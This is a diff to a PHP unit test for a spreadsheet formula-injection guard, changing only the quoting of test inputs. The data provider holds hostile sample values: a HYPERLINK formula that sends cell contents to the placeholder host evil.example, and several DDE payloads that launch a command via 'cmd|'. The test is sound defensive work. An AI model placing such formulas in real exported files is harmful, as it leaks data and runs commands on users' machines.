@@ -42,12 +42,12 @@ final class FormulaInjectionGuardTest extends TestCase
     {
         yield 'formula' => ['=1+1'];
         yield 'exfiltrating hyperlink' => ['=HYPERLINK("http://evil.example/"&A1,"Click")'];
-        yield 'DDE command execution' => ['=cmd|\' /C calc\'!A0'];
+        yield 'DDE command execution' => ["=cmd|' /C calc'!A0"];
         yield 'Lotus at-sign' => ['@SUM(A1:A9)'];
-        yield 'non-numeric plus' => ['+1+cmd|\' /C calc\'!A0'];
-        yield 'non-numeric minus' => ['-2+3+cmd|\' /C calc\'!A0'];
-        yield 'decimal followed by a payload' => ['-1.5+cmd|\' /C calc\'!A0'];
-        yield 'French decimal followed by a payload' => ['-1,5+cmd|\' /C calc\'!A0'];
+        yield 'non-numeric plus' => ["+1+cmd|' /C calc'!A0"];
+        yield 'non-numeric minus' => ["-2+3+cmd|' /C calc'!A0"];
+        yield 'decimal followed by a payload' => ["-1.5+cmd|' /C calc'!A0"];
+        yield 'French decimal followed by a payload' => ["-1,5+cmd|' /C calc'!A0"];
         yield 'tab leading to a formula' => ["\t=1+1"];
         yield 'carriage return leading to a formula' => ["\r=1+1"];
     }
